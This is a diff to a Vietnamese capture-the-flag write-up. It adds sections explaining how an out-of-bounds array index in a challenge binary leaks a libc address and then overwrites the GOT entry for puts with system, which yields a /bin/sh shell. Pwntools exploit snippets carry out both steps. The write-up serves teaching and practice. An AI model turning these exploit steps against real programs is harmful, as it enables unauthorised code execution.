@@ -304,8 +304,70 @@ Mà chương trình chỉ kiểm tra giới hạn dương `>= 31` chứ không �
 
 <br>
 
-Bên trên `table` chứa các dữ liệu ta có thể khai thác:
+Bên trên `table` có dữ liệu ta có thể khai thác:
 
 <img width="940" height="535" alt="image" src="https://github.com/user-attachments/assets/5836cbb1-41a5-4852-85df-e4d238ca934b" />
 
 Đi về phía index âm của `table` là bảng `GOT` nơi chứa địa chỉ các hàm thực thi của libc. 
+
+## 1. Leak libc
+
+Tuy PIE tắt nhưng trong binary không có gadget hữu ích cho việc khai thác nên cần leak libc.
+
+Tại case 2 có lệnh `printf("gia tri: %#lx\n", table[v4])`.
+
+Sử dụng lỗ hổng out of bounds để in ra địa chỉ libc nằm trước `table`.
+
+Tính index:
+
+<img width="947" height="577" alt="image" src="https://github.com/user-attachments/assets/76ed0565-40b5-4b9e-9007-b6d534db6d47" />
+
+Bây giờ dùng index này nhập vào để leak libc.
+
+- Script:
+
+```py
+p.sendlineafter(b'lua chon>',b'2')   
+p.sendlineafter(b'vi tri:',str(-15).encode()) #index
+p.recvuntil(b'gia tri: ')
+libc_leak=int(p.recvline()[:-1],16)
+libc.address=libc_leak-0x60100
+log.info('libc.address: '+hex(libc.address))
+```
+
+<img width="707" height="370" alt="image" src="https://github.com/user-attachments/assets/1af2f432-6bb3-4d2a-9659-b160f2704237" />
+
+## 2. GOT overwrite
+
+Trước đó ta thấy mitigation là Partial RELRO tức không chặn hoàn toàn quyền ghi. 
+
+Tại case 1 có lệnh `table[v6] = v5`.
+
+Dùng out of bounds để ghi đè bảng `GOT`. Bây giờ cần cân nhắc xem cần ghi đè system lên hàm nào.
+
+<img width="737" height="257" alt="image" src="https://github.com/user-attachments/assets/40549b3b-b92a-41ab-9474-5b6df89fad07" />
+
+Vì system cần có tham số thứ nhất là địa chỉ đến chuỗi '/bin/sh' nên ghi đè hàm `puts` sẽ khả thi. Vì tham số đầu của `puts` là note chính là biến mà ta có thể ghi đè.
+
+Lúc này ta tính index đến `puts`:
+
+<img width="935" height="576" alt="image" src="https://github.com/user-attachments/assets/c20b7435-2d73-4e29-b9e8-29839f9343a2" />
+
+Nhập index vào ghi đè `puts` và truyền tham số
+
+- Script:
+
+```py
+p.sendlineafter(b'lua chon>',b'1')
+p.sendlineafter(b'vi tri:',str(-16).encode())
+p.sendlineafter(b'gia tri:',hex(libc.sym['system']).encode()) #got overwrite
+
+p.sendlineafter(b'lua chon>',b'3')    #nhập vào note /bin/sh
+p.sendlineafter(b'loi nhan:',b'/bin/sh\0')
+
+p.sendlineafter(b'lua chon>',b'4')    #gọi system
+```
+
+
+
+
